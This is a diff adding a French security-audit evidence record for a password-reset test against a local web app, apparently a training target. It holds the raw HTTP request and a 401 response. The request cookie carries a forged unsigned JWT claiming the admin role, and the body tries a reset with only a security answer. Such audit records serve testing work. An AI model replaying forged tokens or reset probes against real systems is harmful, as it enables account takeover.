@@ -1,0 +1,40 @@
+=== PREUVE T12 — reinitialisation mot de passe ===
+Date (UTC)   : 2026-12-02T18:43:56Z
+Cible        : http://127.0.0.1:3000
+Compte       : -
+Outil        : script Python (requests) — à rejouer dans Caido Replay / Burp Repeater
+Référentiel  : A07:2025 Authentication Failures
+Observation  : réinitialisation sans session ni confirmation par courriel, avec la seule réponse secrète
+Verdict      : CONFORME
+
+--- REQUÊTE ---
+POST http://127.0.0.1:3000/rest/user/reset-password HTTP/1.1
+User-Agent: python-requests/2.33.0
+Accept-Encoding: gzip, deflate
+Accept: */*
+Connection: keep-alive
+Cookie: token=eyJhbGciOiAibm9uZSIsICJ0eXAiOiAiSldUIn0.eyJkYXRhIjogeyJpZCI6IDEsICJlbWFpbCI6ICJhZG1pbkBqdWljZS1zaC5vcCIsICJyb2xlIjogImFkbWluIn0sICJpYXQiOiAxNzk2MjM3MDM0LCAiZXhwIjogMTc5NjI0MDYzNH0.
+Content-Length: 110
+Content-Type: application/json
+
+{"email": "auditeur.b.f13310@example.com", "answer": "bravo", "new": "NewPass!2026", "repeat": "NewPass!2026"}
+
+--- RÉPONSE ---
+HTTP/1.1 401 Unauthorized
+Access-Control-Allow-Origin: *
+X-Content-Type-Options: nosniff
+X-Frame-Options: SAMEORIGIN
+Permissions-Policy: payment=(self)
+X-Recruiting: /#/jobs
+X-RateLimit-Limit: 100
+X-RateLimit-Remaining: 99
+Date: Wed, 02 Dec 2026 18:43:56 GMT
+X-RateLimit-Reset: 1796237337
+Content-Type: text/html; charset=utf-8
+Content-Length: 34
+ETag: W/"22-pKf21LHLRtt7tz87UOfXryoVL/s"
+Vary: Accept-Encoding
+Connection: keep-alive
+Keep-Alive: timeout=5
+
+Wrong answer to security question.
